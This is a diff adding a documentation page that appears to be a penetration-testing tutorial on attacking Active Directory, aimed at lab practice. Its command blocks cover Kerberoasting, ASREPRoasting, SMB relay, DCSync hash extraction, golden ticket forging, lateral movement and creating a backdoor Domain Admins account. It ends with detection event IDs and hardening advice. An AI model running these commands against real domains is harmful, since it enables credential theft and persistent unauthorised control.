@@ -1,0 +1,217 @@
+---
+title: 'Active Directory Enumeration & Exploitation'
+description: 'Comprehensive guide to Active Directory enumeration, exploitation, and post-exploitation techniques'
+icon: 'users'
+---
+
+# Active Directory Enumeration & Exploitation
+
+Active Directory (AD) environments are common in enterprise networks and present unique attack opportunities. This guide covers enumeration techniques, common vulnerabilities, and exploitation methods.
+
+## Enumeration Phase
+
+### Initial Reconnaissance
+
+Start with basic network discovery to identify domain controllers and AD services:
+
+```bash
+# Nmap scan for common AD ports
+nmap -p 53,88,135,139,389,445,464,593,636,1433,3268,3269 \
+     -sV -sC target-ip
+
+# SMB enumeration
+enum4linux -a target-ip
+smbclient -L //target-ip -N
+```
+
+### LDAP Enumeration
+
+LDAP provides valuable information about the AD structure:
+
+```bash
+# Anonymous LDAP bind (if allowed)
+ldapsearch -h target-ip -x -s base namingcontexts
+
+# Enumerate users with credentials
+ldapsearch -h target-ip -x -D "DOMAIN\\username" -w password \
+           -b "DC=domain,DC=com" "(objectClass=user)" sAMAccountName
+```
+
+### Kerberos Enumeration
+
+Identify valid users through Kerberos pre-authentication:
+
+```bash
+# User enumeration via Kerberos
+kerbrute userenum --dc target-ip -d domain.com users.txt
+
+# Check for ASREPRoasting
+GetNPUsers.py domain.com/users.txt -dc-ip target-ip
+```
+
+## Common Vulnerabilities
+
+### ASREPRoasting
+
+Users without Kerberos pre-authentication enabled:
+
+```bash
+# Find vulnerable users
+GetNPUsers.py domain.com/ -usersfile users.txt -dc-ip target-ip
+
+# Crack the hash
+hashcat -m 18200 hashes.txt /usr/share/wordlists/rockyou.txt
+```
+
+### Kerberoasting
+
+Service accounts with weak passwords:
+
+```bash
+# Request service tickets
+GetUserSPNs.py domain.com/username:password -dc-ip target-ip
+
+# Crack service account passwords
+hashcat -m 13100 spn.txt /usr/share/wordlists/rockyou.txt
+```
+
+### SMB Relay Attacks
+
+Exploit SMB signing requirements:
+
+```bash
+# Check SMB signing
+crackmapexec smb target-ip --gen-relay-list relay_targets.txt
+
+# Set up relay attack
+responder -I eth0
+ntlmrelayx.py -tf relay_targets.txt -smb2support
+```
+
+## Exploitation Techniques
+
+### BloodHound Analysis
+
+Map AD attack paths using BloodHound:
+
+```bash
+# Collect data with SharpHound
+.\SharpHound.exe -c all
+
+# Or remotely with BloodHound.py
+bloodhound-python -u username -p password -d domain.com -dc dc01.domain.com -c all
+
+# Analyze in BloodHound GUI
+# Look for shortest paths to Domain Admin
+```
+
+### DCSync Attack
+
+Extract password hashes from domain controllers:
+
+```bash
+# Perform DCSync (requires appropriate permissions)
+secretsdump.py domain.com/username:password@dc01.domain.com
+
+# Target specific user
+secretsdump.py domain.com/username:password@dc01.domain.com -just-dc-user krbtgt
+```
+
+### Golden Ticket Attack
+
+Create persistent backdoors with golden tickets:
+
+```bash
+# Get KRBTGT hash
+secretsdump.py domain.com/admin:password@dc01.domain.com
+
+# Generate golden ticket
+ticketer.py -nthash <krbtgt_hash> -domain-sid <domain_sid> -domain domain.com goldenuser
+
+# Use the ticket
+export KRB5CCNAME=goldenuser.ccache
+psexec.py domain.com/goldenuser@dc01.domain.com -k -no-pass
+```
+
+## Post-Exploitation
+
+### Lateral Movement
+
+Move through the network using compromised credentials:
+
+```bash
+# WMI execution
+wmiexec.py domain.com/username:password@target-ip
+
+# PSExec
+psexec.py domain.com/username:password@target-ip
+
+# Remote PowerShell
+ evil-winrm -i target-ip -u username -p password
+```
+
+### Persistence
+
+Maintain access to the AD environment:
+
+```bash
+# Create backdoor user
+net user backdoor Password123! /add /domain
+net group "Domain Admins" backdoor /add /domain
+
+# Modify GPO for persistence
+# Requires appropriate permissions
+```
+
+## Detection & Defense
+
+### Blue Team Detection
+
+Monitor for these attack indicators:
+
+- Unusual Kerberos ticket requests
+- SMB relay attempts
+- DCSync operations
+- BloodHound collection activities
+- Golden ticket usage
+
+### Defensive Measures
+
+<AccordionGroup>
+<Accordion title="Hardening Recommendations">
+- Enable Kerberos pre-authentication for all users
+- Implement strong password policies for service accounts
+- Enable SMB signing on all systems
+- Monitor for DCSync operations
+- Implement tiered administration model
+</Accordion>
+
+<Accordion title="Detection Rules">
+- Monitor Event ID 4768 (Kerberos TGT requests)
+- Alert on Event ID 4662 (DCSync operations)
+- Track Event ID 4624 (logon events)
+- Monitor for BloodHound collection tools
+</Accordion>
+</AccordionGroup>
+
+## Practice Machines
+
+<CardGroup cols={2}>
+<Card title="Easy AD Machines" icon="star" href="/writeups/easy-ad">
+  Forest, Sauna, Driver
+</Card>
+
+<Card title="Medium AD Machines" icon="star" href="/writeups/medium-ad">
+  Resolute, Cascade, Fuse
+</Card>
+</CardGroup>
+
+---
+
+**Key Takeaways:**
+- Enumeration is crucial - understand the AD structure before attacking
+- Service accounts often have weak passwords and excessive privileges
+- BloodHound reveals attack paths that manual enumeration might miss
+- Always consider detection and defensive measures
+
+**Next Steps:** Practice these techniques on HTB AD machines and build your own lab environment for testing.
